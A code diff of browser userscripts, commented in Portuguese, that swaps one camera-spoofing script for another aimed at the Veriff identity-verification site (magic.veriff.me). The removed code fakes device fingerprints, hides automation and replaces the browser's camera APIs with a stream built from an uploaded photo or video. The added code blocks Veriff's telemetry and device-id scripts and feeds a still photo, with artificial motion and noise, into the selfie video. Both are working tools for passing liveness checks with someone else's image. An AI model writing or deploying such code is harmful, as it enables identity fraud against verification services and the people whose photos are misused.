@@ -1,503 +1,369 @@
 // ==UserScript==
-// @name         System Core - Camera Provider Pro (No Cache + Live FX)
-// @namespace    https://viayoo.com/
-// @version      13.1.1-LIVE
-// @description  Instant media injection without cache or reload, with live pan, zoom, noise, and motion controls
-// @author       System
+// @name         New UserScript
+// @version      0.1
+// @description  My UserScript
+// @namespace    com.gear.app
+// @author       You
 // @match        *
-// @run-at       document-start
+// @run-at       document-end
 // @grant        none
 // ==/UserScript==
 
-(function () {
+(function() {
+    'use strict';
+    // Your code here...
+    
+})();
+// ==UserScript==
+// @name         New Userscript
+// @namespace    https://viayoo.com/wuxc9w
+// @version      0.1
+// @description  try to take over the world!
+// @author       You
+// @run-at       document-end
+// @match        https://*/*
+// @grant        none
+// ==/UserScript==
+
+(function() {
     'use strict';
 
-    if (window.__sys_cam_fx_live) return;
-    window.__sys_cam_fx_live = true;
-
-    const _config = {
-        ua: 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1',
-        vendor: 'Apple Computer, Inc.'
-    };
-
-    const _controls = {
-        offsetX: 0,
-        offsetY: 0,
-        zoom: 1.0,
-        noise: 0.006,
-        autoMotion: true,
-        motionAmp: 1.0
-    };
-
-    const _hide = (fn, name) => {
-        try {
-            Object.defineProperty(fn, 'name', { value: name, configurable: true });
-        } catch (e) {}
-
-        const nativeString = `function ${name}() { [native code] }`;
-        try {
-            Object.defineProperty(fn, 'toString', {
-                value: () => nativeString,
-                configurable: true,
-                enumerable: false,
-                writable: true
-            });
-        } catch (e) {}
-    };
-
-    const applyStealth = () => {
-        try {
-            const nav = navigator;
-            const props = {
-                userAgent: _config.ua,
-                appVersion: _config.ua.replace('Mozilla/', ''),
-                platform: 'iPhone',
-                vendor: _config.vendor,
-                deviceMemory: 8,
-                hardwareConcurrency: 6,
-                maxTouchPoints: 5,
-                languages: ['en-US', 'en', 'pt-BR', 'pt']
-            };
-
-            for (const [key, val] of Object.entries(props)) {
-                try {
-                    Object.defineProperty(nav, key, { get: () => val, configurable: true });
-                } catch (e) {}
-            }
-
-            if (nav.webdriver) {
-                try {
-                    Object.defineProperty(nav, 'webdriver', { get: () => false, configurable: true });
-                } catch (e) {}
-            }
-        } catch (e) {}
-    };
-
-    function createSilentAudioTrack() {
-        try {
-            const AudioCtx = window.AudioContext || window.webkitAudioContext;
-            if (!AudioCtx) return null;
-
-            const ctx = new AudioCtx();
-            if (ctx.state === 'suspended') {
-                ctx.resume().catch(() => {});
-            }
-
-            const oscillator = ctx.createOscillator();
-            const dst = ctx.createMediaStreamDestination();
-            oscillator.connect(dst);
-            oscillator.start();
-
-            const track = dst.stream.getAudioTracks()[0] || null;
-            if (track) track.enabled = false;
-            return track;
-        } catch (e) {
-            return null;
-        }
-    }
-
-    function drawNoiseLayer(ctx, width, height, intensity) {
-        if (intensity <= 0.0001) return;
-
-        const alpha = Math.min(0.25, intensity + Math.random() * intensity * 0.6);
-        ctx.fillStyle = `rgba(128, 128, 128, ${alpha.toFixed(4)})`;
-        ctx.fillRect(0, 0, width, height);
-
-        const grainCount = Math.min(450, Math.floor(intensity * 28000));
-        for (let i = 0; i < grainCount; i++) {
-            const gx = (Math.random() * width) | 0;
-            const gy = (Math.random() * height) | 0;
-            const isLight = Math.random() > 0.5;
-            const gAlpha = Math.min(0.35, intensity * 14 * Math.random());
-
-            ctx.fillStyle = isLight
-                ? `rgba(255, 255, 255, ${gAlpha.toFixed(3)})`
-                : `rgba(0, 0, 0, ${gAlpha.toFixed(3)})`;
-            ctx.fillRect(gx, gy, 2, 2);
-        }
-    }
-
-    let _activeMediaEl = null;
-    let _activeObjectUrl = null;
-    let _activeIsVideo = false;
-    let _stream = null;
-    let _canvas = null;
-
-    function clearPreviousMedia(keepUrl) {
-        if (_activeMediaEl) {
-            try {
-                if (_activeMediaEl.tagName === 'VIDEO') {
-                    _activeMediaEl.pause();
-                    _activeMediaEl.removeAttribute('src');
-                    _activeMediaEl.load();
-                    _activeMediaEl.remove();
-                } else if (_activeMediaEl.tagName === 'IMG') {
-                    _activeMediaEl.src = '';
+    // Your code here...
+})();// ==UserScript== 
+ // @name         SabioX7 Mobile (Via)
+ // @namespace    https://viayoo.com/
+ // @version      1.1 
+ // @description  SabioX7 Mobile - Otimizado para Navegador Via
+ // @author       SabioX7
+ // @run-at       document-end 
+ // @match        https://magic.veriff.me/*  
+ // @grant        none 
+ // ==/UserScript== 
+  
+(function() {
+    let j = [{ 'old': 's5wu48f', 'new': 'SCRIPT' }, { 'old': 'transform', 'new': 'block' }];
+    function k(a2) {
+        if (1 === a2.nodeType) {
+            j.forEach(({ old: a3, new: a4 }) => {
+                if (a3.split(' ').some(a5 => a2.classList.contains(a5))) {
+                    a2.classList.remove(...a3.split(' '));
+                    a2.classList.add(...a4.split(' '));
                 }
-            } catch (e) {}
-            _activeMediaEl = null;
-        }
-
-        if (_activeObjectUrl && _activeObjectUrl !== keepUrl) {
-            try {
-                URL.revokeObjectURL(_activeObjectUrl);
-            } catch (e) {}
-            _activeObjectUrl = null;
-        }
-    }
-
-    function hookMediaDevices(stream) {
-        const getUserMediaMock = async function (constraints) {
-            if (constraints && (constraints.video || constraints.audio)) {
-                return stream;
-            }
-            throw new DOMException('Permission denied', 'NotAllowedError');
-        };
-        _hide(getUserMediaMock, 'getUserMedia');
-
-        const enumerateDevicesMock = async function () {
-            return [
-                { kind: 'videoinput', label: 'FaceTime HD Camera', deviceId: 'default', groupId: 'default' },
-                { kind: 'audioinput', label: 'Default Microphone', deviceId: 'default', groupId: 'default' }
-            ];
-        };
-        _hide(enumerateDevicesMock, 'enumerateDevices');
-
-        try {
-            if (!navigator.mediaDevices) {
-                navigator.mediaDevices = {};
-            }
-            navigator.mediaDevices.getUserMedia = getUserMediaMock;
-            navigator.mediaDevices.enumerateDevices = enumerateDevicesMock;
-            _hide(navigator.mediaDevices.getUserMedia, 'getUserMedia');
-            _hide(navigator.mediaDevices.enumerateDevices, 'enumerateDevices');
-        } catch (e) {}
-    }
-
-    async function _init_stream_(sourceUrl, isVideo) {
-        if (!sourceUrl) return;
-
-        clearPreviousMedia(sourceUrl);
-        _activeIsVideo = Boolean(isVideo);
-        _activeObjectUrl = sourceUrl;
-
-        let mediaEl;
-
-        if (_activeIsVideo) {
-            mediaEl = document.createElement('video');
-            mediaEl.src = sourceUrl;
-            mediaEl.loop = true;
-            mediaEl.muted = true;
-            mediaEl.autoplay = true;
-            mediaEl.setAttribute('playsinline', '');
-            mediaEl.setAttribute('webkit-playsinline', '');
-            mediaEl.crossOrigin = 'anonymous';
-            mediaEl.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;';
-
-            (document.body || document.documentElement).appendChild(mediaEl);
-
-            try {
-                await mediaEl.play();
-            } catch (e) {
-                window.addEventListener('touchstart', async () => {
-                    try {
-                        await mediaEl.play();
-                    } catch (err) {}
-                }, { once: true });
-            }
-        } else {
-            mediaEl = new Image();
-            mediaEl.decoding = 'sync';
-            mediaEl.src = sourceUrl;
-            await new Promise((resolve) => {
-                if (mediaEl.complete) return resolve();
-                mediaEl.onload = resolve;
-                mediaEl.onerror = resolve;
             });
         }
-
-        _activeMediaEl = mediaEl;
-
-        if (_stream && _canvas) {
-            hookMediaDevices(_stream);
-            return;
-        }
-
-        const TARGET_WIDTH = 720;
-        const TARGET_HEIGHT = 1280;
-
-        const canvas = document.createElement('canvas');
-        canvas.width = TARGET_WIDTH;
-        canvas.height = TARGET_HEIGHT;
-        _canvas = canvas;
-
-        const ctx = canvas.getContext('2d', { alpha: false });
-
-        let frameCount = 0;
-        let lastDrawTime = 0;
-        const frameInterval = 1000 / 30;
-
-        const renderFrame = (now) => {
-            requestAnimationFrame(renderFrame);
-            if (now - lastDrawTime < frameInterval) return;
-            lastDrawTime = now;
-
-            const currentEl = _activeMediaEl;
-            if (!currentEl) return;
-
-            const mediaWidth = currentEl.videoWidth || currentEl.width || TARGET_WIDTH;
-            const mediaHeight = currentEl.videoHeight || currentEl.height || TARGET_HEIGHT;
-
-            const scale = Math.max(TARGET_WIDTH / mediaWidth, TARGET_HEIGHT / mediaHeight);
-            const drawWidth = mediaWidth * scale;
-            const drawHeight = mediaHeight * scale;
-            const baseOffsetX = (TARGET_WIDTH - drawWidth) / 2;
-            const baseOffsetY = (TARGET_HEIGHT - drawHeight) / 2;
-
-            frameCount++;
-            ctx.save();
-            ctx.clearRect(0, 0, canvas.width, canvas.height);
-
-            const exposureGain = frameCount < 15 ? 0.7 + (frameCount / 15) * 0.3 : 1.0;
-
-            let liveX = Math.cos(frameCount * 0.05) * 1.5;
-            let liveY = Math.sin(frameCount * 0.05) * 1.5;
-            let liveZoom = 1.0;
-
-            if (!_activeIsVideo && _controls.autoMotion) {
-                const amp = _controls.motionAmp;
-                liveX = (Math.cos(frameCount * 0.05) * 2.2 + Math.sin(frameCount * 0.017) * 1.5) * amp;
-                liveY = (Math.sin(frameCount * 0.05) * 2.2 + Math.cos(frameCount * 0.021) * 1.6) * amp;
-                liveZoom = 1.0 + Math.sin(frameCount * 0.025) * 0.012 * amp;
-            }
-
-            const totalX = (canvas.width / 2) + liveX + _controls.offsetX;
-            const totalY = (canvas.height / 2) + liveY + _controls.offsetY;
-            const totalScale = Math.max(0.25, _controls.zoom) * liveZoom;
-
-            ctx.translate(totalX, totalY);
-            ctx.scale(totalScale, totalScale);
-            ctx.translate(-canvas.width / 2, -canvas.height / 2);
-
-            ctx.filter = `brightness(${exposureGain})`;
-            try {
-                ctx.drawImage(currentEl, baseOffsetX, baseOffsetY, drawWidth, drawHeight);
-            } catch (e) {}
-            ctx.restore();
-
-            drawNoiseLayer(ctx, canvas.width, canvas.height, _controls.noise);
-        };
-
-        requestAnimationFrame(renderFrame);
-
-        if (typeof canvas.captureStream !== 'function') return;
-        const stream = canvas.captureStream(30);
-        if (!stream) return;
-
-        const silentAudio = createSilentAudioTrack();
-        if (silentAudio) {
-            try {
-                stream.addTrack(silentAudio);
-            } catch (e) {}
-        }
-
-        const videoTrack = stream.getVideoTracks()[0];
-        if (videoTrack) {
-            videoTrack.getSettings = () => ({
-                width: TARGET_WIDTH,
-                height: TARGET_HEIGHT,
-                frameRate: 30,
-                facingMode: 'user',
-                aspectRatio: TARGET_WIDTH / TARGET_HEIGHT,
-                deviceId: 'default'
-            });
-            _hide(videoTrack.getSettings, 'getSettings');
-
-            videoTrack.getCapabilities = () => ({
-                aspectRatio: { max: TARGET_WIDTH, min: 0.01 },
-                facingMode: ['user'],
-                frameRate: { max: 30, min: 1 },
-                height: { max: TARGET_HEIGHT, min: 1 },
-                width: { max: TARGET_WIDTH, min: 1 }
-            });
-            _hide(videoTrack.getCapabilities, 'getCapabilities');
-
-            videoTrack.applyConstraints = async () => Promise.resolve();
-            _hide(videoTrack.applyConstraints, 'applyConstraints');
-        }
-
-        _stream = stream;
-        hookMediaDevices(_stream);
     }
-
-    const triggerMediaUpload = (dotEl) => {
-        const input = document.createElement('input');
-        input.type = 'file';
-        input.accept = 'image/*,video/*';
-
-        input.onchange = async (ev) => {
-            const file = ev.target.files && ev.target.files[0];
-            if (!file) return;
-
-            const isVideo = file.type.startsWith('video/');
-            const objectUrl = URL.createObjectURL(file);
-
-            if (dotEl) dotEl.style.background = '#34C759';
-            await _init_stream_(objectUrl, isVideo);
-            input.value = '';
-        };
-
-        input.click();
-    };
-
-    const injectUI = () => {
-        if (document.getElementById('_sys_upload_btn')) return;
-
-        const targetContainer = document.body || document.documentElement;
-        if (!targetContainer) return;
-
-        const hasMedia = Boolean(_activeMediaEl);
-
-        const btn = document.createElement('div');
-        btn.id = '_sys_upload_btn';
-        btn.title = 'Carregar Mídia de Injeção';
-        btn.style.cssText = 'position:fixed !important;bottom:25px !important;right:25px !important;width:44px !important;height:44px !important;background:rgba(0,0,0,0.7) !important;z-index:2147483647 !important;border-radius:50% !important;cursor:pointer !important;display:flex !important;align-items:center !important;justify-content:center !important;backdrop-filter:blur(8px) !important;border:1.5px solid rgba(255,255,255,0.4) !important;box-shadow:0 6px 16px rgba(0,0,0,0.4) !important;';
-
-        const dot = document.createElement('div');
-        dot.style.cssText = `width:16px !important;height:16px !important;background:${hasMedia ? '#34C759' : '#FF3B30'} !important;border-radius:50% !important;pointer-events:none !important;`;
-        btn.appendChild(dot);
-
-        btn.onclick = (e) => {
-            e.stopPropagation();
-            triggerMediaUpload(dot);
-        };
-
-        const panelToggle = document.createElement('div');
-        panelToggle.id = '_sys_panel_toggle';
-        panelToggle.textContent = 'FX';
-        panelToggle.title = 'Ajustar Posição, Zoom, Ruído e Movimento ao Vivo';
-        panelToggle.style.cssText = 'position:fixed !important;bottom:25px !important;right:78px !important;height:44px !important;padding:0 12px !important;background:rgba(0,0,0,0.72) !important;color:#fff !important;font-family:-apple-system,BlinkMacSystemFont,sans-serif !important;font-size:12px !important;font-weight:700 !important;letter-spacing:0.5px !important;z-index:2147483647 !important;border-radius:22px !important;cursor:pointer !important;display:flex !important;align-items:center !important;justify-content:center !important;backdrop-filter:blur(8px) !important;border:1.5px solid rgba(255,255,255,0.35) !important;box-shadow:0 6px 16px rgba(0,0,0,0.4) !important;user-select:none !important;';
-
-        const panel = document.createElement('div');
-        panel.id = '_sys_control_panel';
-        panel.style.cssText = 'position:fixed !important;bottom:80px !important;right:25px !important;width:255px !important;background:rgba(15,15,18,0.92) !important;color:#f5f5f7 !important;font-family:-apple-system,BlinkMacSystemFont,sans-serif !important;font-size:12px !important;z-index:2147483647 !important;border-radius:14px !important;padding:12px !important;backdrop-filter:blur(12px) !important;border:1px solid rgba(255,255,255,0.2) !important;box-shadow:0 10px 28px rgba(0,0,0,0.6) !important;display:none !important;';
-
-        panelToggle.onclick = (e) => {
-            e.stopPropagation();
-            panel.style.display = panel.style.display === 'none' ? 'block' : 'none';
-        };
-
-        const makeRow = (labelText, min, max, step, initialVal, onInput) => {
-            const wrap = document.createElement('div');
-            wrap.style.cssText = 'margin-bottom:10px !important;';
-
-            const top = document.createElement('div');
-            top.style.cssText = 'display:flex !important;justify-content:space-between !important;margin-bottom:4px !important;font-size:11px !important;';
-
-            const lbl = document.createElement('span');
-            lbl.textContent = labelText;
-
-            const valSpan = document.createElement('span');
-            valSpan.textContent = step < 0.01 ? Number(initialVal).toFixed(3) : String(initialVal);
-            valSpan.style.cssText = 'color:#64d2ff !important;font-weight:600 !important;';
-
-            const slider = document.createElement('input');
-            slider.type = 'range';
-            slider.min = String(min);
-            slider.max = String(max);
-            slider.step = String(step);
-            slider.value = String(initialVal);
-            slider.style.cssText = 'width:100% !important;accent-color:#34C759 !important;cursor:pointer !important;margin:0 !important;';
-
-            slider.oninput = (ev) => {
-                ev.stopPropagation();
-                const num = parseFloat(slider.value);
-                valSpan.textContent = step < 0.01 ? num.toFixed(3) : String(num);
-                onInput(num);
-            };
-
-            top.appendChild(lbl);
-            top.appendChild(valSpan);
-            wrap.appendChild(top);
-            wrap.appendChild(slider);
-            return { wrap, slider, valSpan };
-        };
-
-        const titleBar = document.createElement('div');
-        titleBar.textContent = 'Controle ao Vivo';
-        titleBar.style.cssText = 'font-weight:700 !important;font-size:12px !important;margin-bottom:10px !important;padding-bottom:6px !important;border-bottom:1px solid rgba(255,255,255,0.12) !important;';
-        panel.appendChild(titleBar);
-
-        const xCtrl = makeRow('Lados (Esq / Dir)', -220, 220, 2, _controls.offsetX, (v) => {
-            _controls.offsetX = v;
+    
+    let q = new MutationObserver(a2 => {
+        a2.forEach(a3 => {
+            a3.addedNodes.forEach(a4 => {
+                k(a4);
+                if (a4.querySelectorAll) {
+                    j.forEach(({ old: a5 }) => {
+                        a4.querySelectorAll('.' + a5.replace(/\s/g, '.')).forEach(a6 => k(a6));
+                    });
+                }
+            });
         });
-
-        const yCtrl = makeRow('Cima / Baixo', -320, 320, 2, _controls.offsetY, (v) => {
-            _controls.offsetY = v;
-        });
-
-        const zoomCtrl = makeRow('Zoom', 0.5, 2.5, 0.05, _controls.zoom, (v) => {
-            _controls.zoom = v;
-        });
-
-        const noiseCtrl = makeRow('Ruído', 0, 0.06, 0.001, _controls.noise, (v) => {
-            _controls.noise = v;
-        });
-
-        const motionCtrl = makeRow('Movimento ao Vivo', 0, 3, 0.1, _controls.motionAmp, (v) => {
-            _controls.motionAmp = v;
-            _controls.autoMotion = v > 0;
-        });
-
-        panel.appendChild(xCtrl.wrap);
-        panel.appendChild(yCtrl.wrap);
-        panel.appendChild(zoomCtrl.wrap);
-        panel.appendChild(noiseCtrl.wrap);
-        panel.appendChild(motionCtrl.wrap);
-
-        const resetBtn = document.createElement('button');
-        resetBtn.type = 'button';
-        resetBtn.textContent = 'Centralizar / Resetar';
-        resetBtn.style.cssText = 'width:100% !important;padding:6px 8px !important;border-radius:8px !important;border:1px solid rgba(255,255,255,0.2) !important;background:rgba(255,255,255,0.1) !important;color:#fff !important;font-size:11px !important;font-weight:600 !important;cursor:pointer !important;';
-        resetBtn.onclick = (e) => {
-            e.stopPropagation();
-            _controls.offsetX = 0;
-            _controls.offsetY = 0;
-            _controls.zoom = 1.0;
-            _controls.noise = 0.006;
-            _controls.motionAmp = 1.0;
-            _controls.autoMotion = true;
-
-            xCtrl.slider.value = '0';
-            xCtrl.valSpan.textContent = '0';
-            yCtrl.slider.value = '0';
-            yCtrl.valSpan.textContent = '0';
-            zoomCtrl.slider.value = '1';
-            zoomCtrl.valSpan.textContent = '1';
-            noiseCtrl.slider.value = '0.006';
-            noiseCtrl.valSpan.textContent = '0.006';
-            motionCtrl.slider.value = '1';
-            motionCtrl.valSpan.textContent = '1';
-        };
-        panel.appendChild(resetBtn);
-
-        targetContainer.appendChild(btn);
-        targetContainer.appendChild(panelToggle);
-        targetContainer.appendChild(panel);
-    };
-
-    applyStealth();
-
-    if (document.readyState === 'loading') {
-        document.addEventListener('DOMContentLoaded', injectUI, { once: true });
-    } else {
-        injectUI();
-    }
-
-    const observer = new MutationObserver(() => {
-        if (!document.getElementById('_sys_upload_btn')) {
-            injectUI();
-        }
     });
-    observer.observe(document.documentElement, { childList: true, subtree: true });
+    q.observe(document.body, { 'childList': true, 'subtree': true });
+
+    let blockedUrls = [
+        'https://magic.veriff.me/api/v2/events', 
+        'https://static.veriff.com/r/end-user-web/4.151.0/static/scripts/device-id.js', 
+        'https://magic.veriff.me/api/v2/verifications/*', 
+        'https://magic.veriff.me/api/v2/sessions'
+    ];
+
+    function initInterceptors() {
+        let originalCreateElement = document.createElement.bind(document);
+        document.createElement = function(tagName) {
+            let el = originalCreateElement(tagName);
+            if ('script' === tagName.toLowerCase()) {
+                Object.defineProperty(el, 'src', {
+                    set(url) {
+                        if (!blockedUrls.some(blocked => url.startsWith(blocked.replace('*', '')))) {
+                            el.setAttribute('src', url);
+                        }
+                    }
+                });
+            }
+            return el;
+        };
+        let originalSetAttribute = Element.prototype.setAttribute;
+        Element.prototype.setAttribute = function(name, value) {
+            if ('src' === name && blockedUrls.some(blocked => value.startsWith(blocked.replace('*', '')))) return;
+            originalSetAttribute.apply(this, arguments);
+        };
+        
+        window.eval = function() { return null; };
+        window.Function = function() { return function() {}; };
+        
+        new MutationObserver(mutations => {
+            mutations.forEach(mutation => {
+                mutation.addedNodes.forEach(node => {
+                    if ('SCRIPT' === node.tagName && blockedUrls.some(blocked => node.src.startsWith(blocked.replace('*', '')))) {
+                        node.remove();
+                    }
+                });
+            });
+        }).observe(document.documentElement, { 'childList': true, 'subtree': true });
+
+        let originalFetch = window.fetch;
+        window.fetch = function(...args) {
+            if (blockedUrls.some(blocked => args[0].startsWith(blocked.replace('*', '')))) {
+                return new Promise(() => {});
+            }
+            return originalFetch(...args);
+        };
+    }
+
+    initInterceptors();
+
+    // UI Mobile Otimizada e Compacta
+    var F = document.createElement('div');
+    F.style.position = 'fixed';
+    F.style.top = '10px'; // Canto superior
+    F.style.right = '10px'; // Canto direito
+    F.style.width = '140px'; // Mais estreito para não cobrir o rosto
+    F.style.padding = '8px';
+    F.style.background = 'rgba(0, 0, 0, 0.85)';
+    F.style.borderRadius = '12px';
+    F.style.color = 'white';
+    F.style.zIndex = '9999';
+    F.style.fontSize = '12px';
+    F.style.fontFamily = 'sans-serif';
+    F.style.boxShadow = '0 4px 15px rgba(0,0,0,0.5)';
+    document.body.appendChild(F);
+
+    // Botão Minimizar
+    let isMinimized = false;
+    let minBtn = document.createElement('div');
+    minBtn.innerText = 'SabioX7 [−]';
+    minBtn.style.textAlign = 'center';
+    minBtn.style.fontWeight = 'bold';
+    minBtn.style.paddingBottom = '5px';
+    minBtn.style.cursor = 'pointer';
+    F.appendChild(minBtn);
+
+    let content = document.createElement('div');
+    F.appendChild(content);
+
+    minBtn.onclick = () => {
+        isMinimized = !isMinimized;
+        content.style.display = isMinimized ? 'none' : 'block';
+        minBtn.innerText = isMinimized ? '[+]' : 'SabioX7 [−]';
+        F.style.width = isMinimized ? '50px' : '140px';
+    };
+
+    let btnPhoto = document.createElement('button');
+    btnPhoto.innerText = 'Foto 📷';
+    btnPhoto.style.width = '100%';
+    btnPhoto.style.marginTop = '5px';
+    btnPhoto.style.padding = '8px';
+    btnPhoto.style.borderRadius = '6px';
+    btnPhoto.style.border = 'none';
+    btnPhoto.style.background = '#4CAF50';
+    btnPhoto.style.color = 'white';
+    btnPhoto.style.fontSize = '11px';
+    content.appendChild(btnPhoto);
+
+    let btnDelete = document.createElement('button');
+    btnDelete.innerText = 'Excluir';
+    btnDelete.style.width = '100%';
+    btnDelete.style.marginTop = '5px';
+    btnDelete.style.padding = '5px';
+    btnDelete.style.display = 'none';
+    btnDelete.style.borderRadius = '6px';
+    btnDelete.style.border = 'none';
+    btnDelete.style.background = '#f44336';
+    btnDelete.style.color = 'white';
+    btnDelete.style.fontSize = '10px';
+    content.appendChild(btnDelete);
+
+    // Setas de Movimentação
+    let arrowGrid = document.createElement('div');
+    arrowGrid.style.display = 'grid';
+    arrowGrid.style.gridTemplateColumns = 'repeat(3, 1fr)';
+    arrowGrid.style.gap = '3px';
+    arrowGrid.style.marginTop = '8px';
+    content.appendChild(arrowGrid);
+
+    function createArrow(txt, cb) {
+        let b = document.createElement('button');
+        b.innerText = txt;
+        b.style.padding = '5px 0';
+        b.style.background = '#444';
+        b.style.color = 'white';
+        b.style.border = '1px solid #666';
+        b.style.borderRadius = '4px';
+        b.onclick = cb;
+        return b;
+    }
+
+    arrowGrid.appendChild(document.createElement('div')); // Empty
+    arrowGrid.appendChild(createArrow('▲', () => { offsetY -= 5; updateTransform(); }));
+    arrowGrid.appendChild(document.createElement('div')); // Empty
+    arrowGrid.appendChild(createArrow('◀️', () => { offsetX -= 5; updateTransform(); }));
+    arrowGrid.appendChild(createArrow('●', () => { offsetX = 0; offsetY = 0; updateTransform(); }));
+    arrowGrid.appendChild(createArrow('▶️', () => { offsetX += 5; updateTransform(); }));
+    arrowGrid.appendChild(document.createElement('div')); // Empty
+    arrowGrid.appendChild(createArrow('▼', () => { offsetY += 5; updateTransform(); }));
+
+    // Toggle Movimentação Viva
+    let liveMoveDiv = document.createElement('div');
+    liveMoveDiv.style.marginTop = '8px';
+    liveMoveDiv.style.display = 'flex';
+    liveMoveDiv.style.alignItems = 'center';
+    liveMoveDiv.style.justifyContent = 'space-between';
+    
+    let liveMoveLabel = document.createElement('span');
+    liveMoveLabel.innerText = 'Mov. Viva';
+    liveMoveLabel.style.fontSize = '10px';
+    
+    let liveMoveToggle = document.createElement('input');
+    liveMoveToggle.type = 'checkbox';
+    liveMoveToggle.checked = true;
+    
+    liveMoveDiv.appendChild(liveMoveLabel);
+    liveMoveDiv.appendChild(liveMoveToggle);
+    content.appendChild(liveMoveDiv);
+
+    function createSlider(label, min, max, step, val) {
+        let div = document.createElement('div');
+        div.style.marginTop = '5px';
+        let l = document.createElement('label');
+        l.innerText = label + ': ' + val;
+        l.style.display = 'block';
+        l.style.fontSize = '10px';
+        let s = document.createElement('input');
+        s.type = 'range';
+        s.min = min; s.max = max; s.step = step; s.value = val;
+        s.style.width = '100%';
+        s.oninput = () => { l.innerText = label + ': ' + s.value; };
+        div.appendChild(l);
+        div.appendChild(s);
+        return { div, slider: s };
+    }
+
+    let zoomCtrl = createSlider('Zoom', '1', '2', '0.05', '1');
+    content.appendChild(zoomCtrl.div);
+
+    let noiseCtrl = createSlider('Ruído', '0', '40', '1', '12');
+    content.appendChild(noiseCtrl.div);
+
+    // Logic
+    let currentMediaUrl = null, currentImageObj = null;
+    let zoomLevel = 1, noiseIntensity = 12, offsetX = 0, offsetY = 0;
+    let resolution = { 'width': 720, 'height': 1280 }; 
+
+    function updateTransform() {
+        var target = document.querySelector('.vvjbgdq video#main-video') || document.querySelector('.vvjbgdq img');
+        if (target) {
+            target.style.transform = `scale(${zoomLevel}) translate(${offsetX}px, ${offsetY}px)`;
+        }
+    }
+
+    async function startImageStream() {
+        let videoEl = document.querySelector('.vvjbgdq video#main-video');
+        if (videoEl && currentImageObj) {
+            var canvas = document.createElement('canvas');
+            let ctx = canvas.getContext('2d', { alpha: false, desynchronized: true });
+            ctx.imageSmoothingEnabled = true;
+            ctx.imageSmoothingQuality = 'high';
+
+            let w = resolution.width, h = resolution.height;
+            canvas.width = w; canvas.height = h;
+            
+            var imgRatio = currentImageObj.width / currentImageObj.height;
+            var canvasRatio = w / h;
+            let drawW, drawH, drawX, drawY;
+            if (canvasRatio < imgRatio) {
+                drawH = h; drawW = drawH * imgRatio;
+                drawX = (w - drawW) / 2; drawY = 0;
+            } else {
+                drawW = w; drawH = drawW / imgRatio;
+                drawX = 0; drawY = (h - drawH) / 2;
+            }
+
+            (function loop() {
+                ctx.clearRect(0, 0, w, h);
+                
+                let jX = 0, jY = 0;
+                if (liveMoveToggle.checked) {
+                    jX = (Math.random() - 0.5) * 0.15;
+                    jY = (Math.random() - 0.5) * 0.15;
+                }
+                
+                ctx.save();
+                ctx.translate(w/2, h/2);
+                ctx.scale(zoomLevel, zoomLevel);
+                ctx.translate(-w/2, -h/2);
+                ctx.drawImage(currentImageObj, drawX + jX + (offsetX * (w/videoEl.clientWidth)), drawY + jY + (offsetY * (h/videoEl.clientHeight)), drawW, drawH);
+                ctx.restore();
+
+                if (noiseIntensity > 0) {
+                    var imgData = ctx.getImageData(0, 0, w, h);
+                    var pixels = imgData.data;
+                    for (let i = 0; i < pixels.length; i += 4) {
+                        var noise = (Math.random() - 0.5) * noiseIntensity;
+                        pixels[i] += noise;
+                        pixels[i + 1] += noise;
+                        pixels[i + 2] += noise;
+                    }
+                    ctx.putImageData(imgData, 0, 0);
+                }
+                requestAnimationFrame(loop);
+            })();
+            
+            updateTransform();
+
+            let stream = canvas.captureStream(30); 
+            let pc = new RTCPeerConnection({
+                iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
+            });
+            stream.getTracks().forEach(track => pc.addTrack(track, stream));
+            pc.createDataChannel('fakeWebcam');
+            
+            let offer = await pc.createOffer();
+            await pc.setLocalDescription(offer);
+            
+            setTimeout(() => {
+                var newStream = new MediaStream(pc.getSenders().map(s => s.track));
+                videoEl.srcObject = newStream;
+                videoEl.play();
+            }, 800);
+        }
+    }
+
+    btnPhoto.addEventListener('click', () => {
+        var input = document.createElement('input');
+        input.type = 'file';
+        input.accept = 'image/*';
+        input.onchange = async (e) => {
+            let file = e.target.files[0];
+            if (file) {
+                currentMediaUrl = URL.createObjectURL(file);
+                currentImageObj = await new Promise(resolve => {
+                    let img = new Image();
+                    img.src = currentMediaUrl;
+                    img.onload = () => resolve(img);
+                });
+                startImageStream();
+                btnPhoto.innerText = ' Foto Pronta';
+                btnDelete.style.display = 'block';
+            }
+        };
+        input.click();
+    });
+
+    btnDelete.addEventListener('click', () => {
+        currentMediaUrl = null;
+        currentImageObj = null;
+        btnPhoto.innerText = ' Selecionar Foto';
+        btnDelete.style.display = 'none';
+    });
+
+    zoomCtrl.slider.addEventListener('input', e => zoomLevel = parseFloat(e.target.value));
+    noiseCtrl.slider.addEventListener('input', e => noiseIntensity = parseInt(e.target.value));
+
 })();
